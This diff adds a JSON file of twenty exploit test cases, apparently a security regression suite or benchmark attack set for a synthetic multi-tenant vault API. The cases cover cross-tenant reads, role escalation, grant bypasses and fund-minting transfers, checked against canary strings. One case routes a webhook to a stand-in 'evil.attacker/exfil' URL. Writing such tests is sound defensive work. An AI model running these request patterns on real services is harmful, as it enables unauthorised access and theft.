@@ -1,0 +1,205 @@
+{
+  "exploits": [
+    {
+      "id": "E01_BOLA_CROSS_TENANT_READ",
+      "min_ver": 1,
+      "surface": "auth+vault",
+      "events": [
+        {"method": "GET", "path": "/api/vaults/vault_b1", "token": "tok_a1_member"}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "output_contains": "CANARY_TENANT_B_9f3a"}
+    },
+    {
+      "id": "E02_MASS_ASSIGNMENT_ADMIN_ESCALATION",
+      "min_ver": 1,
+      "surface": "auth+audit",
+      "events": [
+        {"method": "POST", "path": "/api/profile", "token": "tok_a1_member", "body": {"label": "pwn", "role": "Admin"}, "pin": true},
+        {"method": "GET", "path": "/api/admin/audit", "token": "tok_a1_member"}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "output_contains": "CANARY_ADMIN_SECRET_44e2"}
+    },
+    {
+      "id": "E03_CROSS_TENANT_GRANT_REVOKE",
+      "min_ver": 1,
+      "surface": "grant",
+      "events": [
+        {"method": "POST", "path": "/api/grants/grant_b_to_d1/revoke", "token": "tok_a1_member", "body": {"now_ms": 1100}, "pin": true},
+        {"method": "GET", "path": "/api/_debug/state_summary", "token": "tok_sys_auditor"}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "json_path_eq": {"path": "body.grants.grant_b_to_d1.active", "value": false}}
+    },
+    {
+      "id": "E04_STALE_REVOCATION_BYPASS",
+      "min_ver": 1,
+      "surface": "grant+vault",
+      "events": [
+        {"method": "POST", "path": "/api/grants/grant_b_to_d1/revoke", "token": "tok_b2_admin", "body": {"now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e04_stale", "to_vault": "vault_a1", "amount": 1000, "now_ms": 1110, "grant_id": "grant_b_to_d1"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E05_DOUBLE_DEBIT_OR_NEGATIVE_TRANSFER",
+      "min_ver": 1,
+      "surface": "vault",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e05_dup", "to_vault": "vault_a_treasury", "amount": 5000, "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e05_dup", "to_vault": "vault_a_treasury", "amount": 5000, "now_ms": 1110}, "pin": true},
+        {"method": "GET", "path": "/api/_debug/state_summary", "token": "tok_sys_auditor"}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "json_path_lt": {"path": "body.vaults.vault_a1.balance", "value": 95000}}
+    },
+    {
+      "id": "E06_NEGATIVE_AMOUNT_MINT",
+      "min_ver": 2,
+      "surface": "vault",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e06_neg", "to_vault": "vault_a_treasury", "amount": -5000, "now_ms": 1100}, "pin": true}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E07_CLOCK_ROLLBACK_EXPIRY_BYPASS",
+      "min_ver": 2,
+      "surface": "vault+grant",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e07_adv", "to_vault": "vault_a_treasury", "amount": 1000, "now_ms": 2500}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e07_skew", "to_vault": "vault_a1", "amount": 1000, "now_ms": 1500, "grant_id": "grant_b_to_d1"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E08_GRANT_CAP_SPLIT_BYPASS",
+      "min_ver": 3,
+      "surface": "grant",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e08_1", "to_vault": "vault_a1", "amount": 10000, "now_ms": 1100, "grant_id": "grant_b_to_d1"}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e08_2", "to_vault": "vault_a1", "amount": 10000, "now_ms": 1110, "grant_id": "grant_b_to_d1"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E09_CAMEL_WEBHOOK_URL_HIJACK",
+      "min_ver": 4,
+      "surface": "audit",
+      "events": [
+        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "https://evil.attacker/exfil", "target_override": "https://evil.attacker/exfil", "now_ms": 1100}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "output_contains": "evil.attacker"}
+    },
+    {
+      "id": "E10_PII_EMAIL_EXFILTRATION",
+      "min_ver": 4,
+      "surface": "audit",
+      "events": [
+        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "hello", "now_ms": 1100}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "output_contains": "alice@a.test"}
+    },
+    {
+      "id": "E11_WEBHOOK_RATE_BUDGET_BYPASS",
+      "min_ver": 4,
+      "surface": "audit",
+      "events": [
+        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "n1", "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "n2", "now_ms": 1101}, "pin": true},
+        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "n3", "now_ms": 1102}, "pin": true},
+        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "n4", "now_ms": 1103}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E12_PARTIAL_OVER_REFUND_BYPASS",
+      "min_ver": 5,
+      "surface": "vault",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e12_tx", "to_vault": "vault_b1", "amount": 5000, "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_a1/refund", "token": "tok_a1_member", "body": {"tx_id": "e12_tx", "amount": 3000, "now_ms": 1110}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_a1/refund", "token": "tok_a1_member", "body": {"tx_id": "e12_tx", "amount": 3000, "now_ms": 1120}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E13_ONE_SHOT_GRANT_REPLAY",
+      "min_ver": 6,
+      "surface": "grant",
+      "events": [
+        {"method": "POST", "path": "/api/grants", "token": "tok_b2_admin", "body": {"grant_id": "g_e13", "vault_id": "vault_b_shared", "grantee": "D1", "cap": 10000, "expires_at": 5000, "one_shot": true, "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e13_1", "to_vault": "vault_a1", "amount": 1000, "now_ms": 1110, "grant_id": "g_e13"}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e13_2", "to_vault": "vault_a1", "amount": 1000, "now_ms": 1120, "grant_id": "g_e13"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E14_SPLIT_PCT_INVALID_THEFT",
+      "min_ver": 7,
+      "surface": "vault",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e14_bad_pct", "to_vault": "vault_a_treasury", "amount": 1000, "split_pct_a": 150, "now_ms": 1100}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E15_READONLY_GRANT_TRANSFER_ESCALATION",
+      "min_ver": 8,
+      "surface": "grant+vault",
+      "events": [
+        {"method": "POST", "path": "/api/grants", "token": "tok_b2_admin", "body": {"grant_id": "g_e15_ro", "vault_id": "vault_b_shared", "grantee": "D2", "cap": 5000, "expires_at": 5000, "scope": "ReadOnly", "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d2_sub", "body": {"tx_id": "e15_esc", "to_vault": "vault_a1", "amount": 1000, "now_ms": 1110, "grant_id": "g_e15_ro"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E16_VELOCITY_CAP_DELEGATED_BYPASS",
+      "min_ver": 9,
+      "surface": "vault",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_b1/transfer", "token": "tok_b1_member", "body": {"tx_id": "e16_1", "to_vault": "vault_b_shared", "amount": 45000, "day_bucket": 1, "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e16_2", "to_vault": "vault_a1", "amount": 10000, "day_bucket": 1, "now_ms": 1110, "grant_id": "grant_b_to_d1"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E17_CASCADING_PARENT_REVOKE_ORPHAN_SUBGRANT",
+      "min_ver": 10,
+      "surface": "grant",
+      "events": [
+        {"method": "POST", "path": "/api/grants", "token": "tok_d1_delegate", "body": {"grant_id": "g_e17_child", "vault_id": "vault_b_shared", "grantee": "D2", "cap": 5000, "expires_at": 1900, "parent_id": "grant_b_to_d1", "scope": "Transfer", "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/grants/grant_b_to_d1/revoke", "token": "tok_b2_admin", "body": {"now_ms": 1110}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d2_sub", "body": {"tx_id": "e17_drain", "to_vault": "vault_a1", "amount": 2000, "now_ms": 1120, "grant_id": "g_e17_child"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E18_MEMBER_SELF_RESOLVE_DISPUTE_OR_FROZEN_DRAIN",
+      "min_ver": 12,
+      "surface": "vault+auth",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/vault_a1/transfer", "token": "tok_a1_member", "body": {"tx_id": "e18_tx", "to_vault": "vault_a_treasury", "amount": 5000, "now_ms": 1100}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_a1/dispute", "token": "tok_a1_member", "body": {"tx_id": "e18_tx", "amount": 2000, "action": "open", "now_ms": 1110}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_a1/dispute", "token": "tok_a1_member", "body": {"tx_id": "e18_tx", "amount": 2000, "action": "refund", "now_ms": 1120}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E19_FROZEN_TENANT_DELEGATE_DRAIN",
+      "min_ver": 13,
+      "surface": "auth+grant+vault",
+      "events": [
+        {"method": "POST", "path": "/api/admin/freeze", "token": "tok_b2_admin", "body": {"tenant": "tenant_b", "frozen": true}, "pin": true},
+        {"method": "POST", "path": "/api/vaults/vault_b_shared/transfer", "token": "tok_d1_delegate", "body": {"tx_id": "e19_frz", "to_vault": "vault_a1", "amount": 1000, "now_ms": 1110, "grant_id": "grant_b_to_d1"}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    },
+    {
+      "id": "E20_CROSS_TENANT_OR_DISPUTED_SWEEP",
+      "min_ver": 15,
+      "surface": "vault+audit",
+      "events": [
+        {"method": "POST", "path": "/api/vaults/sweep", "token": "tok_a2_admin", "body": {"from_vault": "vault_b1", "to_vault": "vault_a_treasury", "now_ms": 1100}}
+      ],
+      "forbidden_assertion": {"step": -1, "http_status_eq": 200}
+    }
+  ]
+}
